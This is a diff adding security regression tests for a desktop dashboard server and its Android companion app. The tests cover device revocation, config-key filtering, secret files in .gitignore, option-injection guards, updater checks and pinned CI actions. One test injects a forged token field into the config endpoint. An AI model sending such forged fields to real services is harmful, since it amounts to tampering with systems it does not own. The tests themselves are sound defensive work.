+        if client.device_id:
+            server.paired_devices.revoke(client.device_id)     # removed on the PC in that moment
+    monkeypatch.setattr(server.ws_manager, "add", add_then_revoke)
+    with _peer(app, LAN_PEER), app.websocket_connect(WS_URL, headers=APK_ORIGIN) as ws:
+        ws.send_json({"type": "auth", "token": token})
+        assert ws.receive_json()["type"] == "auth_ok"
+        assert _closed_with(ws) == server.WS_CLOSE_UNAUTHORIZED
+
+
+# ── H26: no API docs; save_config takes only settings it knows ────────────────
+
+def test_api_docs_are_not_served(app):
+    for path in ("/openapi.json", "/docs", "/redoc"):
+        assert app.get(path).status_code == 404, path
+
+
+def test_save_config_drops_keys_it_does_not_know(app):
+    with _admin(app) as ws:
+        ws.send_json({"type": "save_config", "data": {"disc_token": "forged", "made_up": 1, "idle_dim_min": 10}})
+        _receive_until(ws, "config_sync")
+    assert server.config.get("disc_token") != "forged" and "made_up" not in server.config
+    assert server.config["idle_dim_min"] == 10
+
+
+def test_gitignore_keeps_secrets_out():
+    text = (Path(__file__).resolve().parent.parent / ".gitignore").read_text(encoding="utf-8")
+    for pattern in (".env", "*.pem", "*.key", "*.jks", "*.p12", "paired_devices.json", "local_control.token",
+                    "spotify_token.json", "wow_characters.json", "android-release.properties", "admin_session.key"):
+        assert pattern in text.split(), pattern
+
+
+def test_uvicorn_trusts_no_forwarded_headers():
+    src = (Path(__file__).resolve().parent.parent / "server.py").read_text(encoding="utf-8")
+    assert src.count("proxy_headers=False") == 2       # the server and --reload (H1)
+
+
+def test_port_and_desktop_entry_names_are_never_options():
+    """H7: a PipeWire port or a .desktop name starting with "-" stays a name."""
+    src = (Path(__file__).resolve().parent.parent / "server.py").read_text(encoding="utf-8")
+    assert '["pw-link", "-d", "--", current_src_port, dest_port]' in src and '["pw-link", "--", src, dest_port]' in src
+    assert src.count('_popen(["gtk-launch", "--", entry])') == 2 and '["gtk-launch", entry]' not in src
+
+
+def test_removing_a_device_voids_the_signed_cover_and_icon_urls(app):
+    """H4: a revoked tablet's old cover / icon URLs stop working, not only after the next track."""
+    with patch("server.media_module.get_cover", return_value=(b"\x89PNG\r\n\x1a\n", "image/png")):
+        signed = server._signed_media({"art_url": "/api/local_art?h=abc"})["art_url"]
+        assert app.get(signed).status_code == 200
+        icon_k = server._sign_icon("firefox")
+        device_id = server.paired_devices.verify(_paired_token())["id"]
+        asyncio.run(server._revoke_device(device_id, server.WS_CLOSE_UNAUTHORIZED, "revoked"))
+        assert app.get(signed).status_code == 404
+        assert server._sign_icon("firefox") != icon_k
+
+
+def test_the_app_updater_fails_closed_on_what_it_cannot_check():
+    """H12: no signers on Android 9+, a version that is not the tag, a failed check's file."""
+    java = (ANDROID / "src/dev/touchdashboard/app/AppUpdater.java").read_text(encoding="utf-8")
+    assert "theirs.isEmpty() && Build.VERSION.SDK_INT >= Build.VERSION_CODES.P" in java
+    assert '("v" + archive.versionName).equals(tag)' in java
+    assert "apk.delete();                   // never left behind" in java
+
+
+def test_release_scripts_check_what_they_use():
+    """H25: release.sh validates its version and stops on a failed upload; setup.sh checks the APK."""
+    root = Path(__file__).resolve().parent.parent
+    release = (root / "scripts/release.sh").read_text(encoding="utf-8")
+    assert '"$VERSION" =~ ^v[0-9]+\\.[0-9]+\\.[0-9]+$' in release
+    assert "data['desktop_version'] = '$VERSION'" not in release and 'python3 - "$VERSION" "$BUMP_APK"' in release
+    assert 'is incomplete.${NC}" >&2\n        exit 1' in release
+    setup = (root / "scripts/setup.sh").read_text(encoding="utf-8")
+    get_apk = setup[setup.index("get_apk() {"):]
+    assert 'r.get("prerelease")' in get_apk and "sha256sum -c" in get_apk
+    iss = (root / "packaging/windows/Detent.iss").read_text(encoding="utf-8")
+    assert "{sys}\\netsh.exe advfirewall" in iss and " netsh advfirewall" not in iss.replace("\\netsh.exe advfirewall", "")
+
+
+def test_workflow_actions_are_pinned_to_commits():
+    """H24: a moved tag cannot change what runs with the release's write token."""
+    for wf in (Path(__file__).resolve().parent.parent / ".github" / "workflows").glob("*.yml"):
+        for uses in re.findall(r"uses:\s*(\S+)", wf.read_text(encoding="utf-8")):
+            assert re.fullmatch(r"[\w.-]+/[\w.-]+@[0-9a-f]{40}", uses), (wf.name, uses)
